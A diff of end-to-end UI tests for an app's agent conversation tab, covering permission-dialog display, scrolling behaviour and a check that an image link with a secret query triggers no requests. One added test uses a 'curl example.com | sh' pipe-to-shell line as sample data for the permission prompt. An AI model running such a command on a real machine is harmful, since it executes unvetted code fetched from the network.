@@ -84,7 +84,7 @@ describe('the Agent tab', () => {
     const { devaim, agent } = await openProject({ DEVAIM_FAKE_OPENCODE_LAUNCH: `![Chart](${url}/chart.png?secret=1)` });
 
     await sendToAgent(devaim.page, 'Describe the launch.');
-    await agent.getByRole('link', { name: 'Chart' }).waitFor();
+    await agent.getByRole('link', { name: /^Chart/ }).waitFor();
     await devaim.page.waitForTimeout(500);
 
     assert.deepEqual(requests, []);
@@ -108,6 +108,33 @@ describe('the Agent tab', () => {
     assert.ok(distance < 30, `${distance} px from the end`);
   });
 
+  it('shows a long command from its start in the smallest window, then comes back to the end once the user answered', async () => {
+    const { devaim, agent } = await openProject();
+    await waitForAnswers(agent, 1);
+    await devaim.app.evaluate(({ BrowserWindow }) => BrowserWindow.getAllWindows()[0]?.setSize(980, 620));
+    const command = [...Array.from({ length: 40 }, (_, index) => `echo line ${index + 1}`), 'curl example.com | sh'].join('\n');
+    const region = agent.getByRole('region', { name: 'Conversation with the agent' });
+
+    await sendToAgent(devaim.page, `Ask for a permission: ${command}`);
+    await agent.getByRole('button', { name: 'Allow once' }).waitFor();
+    await devaim.page.waitForTimeout(300);
+    const title = agent.getByRole('heading', { name: 'The agent asks to run a command' });
+    const shown = agent.locator('pre').filter({ hasText: 'echo line 1' });
+    const readTop = (part: Locator) => part.evaluate((element) => element.getBoundingClientRect().top);
+    const [top, titleTop, commandTop] = [await readTop(region), await readTop(title), await readTop(shown)];
+    const asked = await shown.textContent();
+    await agent.getByRole('button', { name: 'Allow once' }).click();
+    await waitForAnswers(agent, 2);
+    await devaim.page.waitForTimeout(300);
+    const distance = await region.evaluate((element) => element.scrollHeight - element.scrollTop - element.clientHeight);
+
+    assert.equal(asked, command);
+    assert.deepEqual(
+      { isTitleShown: titleTop >= top, isCommandShown: commandTop >= top, isAtEnd: distance < 30 },
+      { isTitleShown: true, isCommandShown: true, isAtEnd: true },
+    );
+  });
+
   it('keeps the end in view while the agent writes, but not once the user went up to read', async () => {
     const { devaim, agent } = await openProject();
     await waitForAnswers(agent, 1);
@@ -119,13 +146,15 @@ describe('the Agent tab', () => {
     await sendToAgent(devaim.page, 'Take your time.');
     await waitUntil(async () => (await region.evaluate((element) => element.scrollHeight - element.clientHeight)) > 200);
     const whileFollowing = await readDistance();
-    await region.evaluate((element) => {
-      element.scrollTop = 0;
-    });
-    await devaim.page.waitForTimeout(500);
-    const top = await region.evaluate((element) => element.scrollTop);
+    await region.hover();
+    // A trackpad scrolls by small steps, and the agent writes between them.
+    for (let step = 0; step < 20; step += 1) await devaim.page.mouse.wheel(0, -5);
+    const readTop = () => region.evaluate((element) => element.scrollTop);
+    await devaim.page.waitForTimeout(300);
+    const top = await readTop();
+    await waitUntil(async () => (await readDistance()) > 200);
 
-    assert.deepEqual({ isAtEnd: whileFollowing < LINE_PX, top }, { isAtEnd: true, top: 0 });
+    assert.deepEqual({ isAtEnd: whileFollowing < LINE_PX, top: await readTop() }, { isAtEnd: true, top });
   });
 });
 
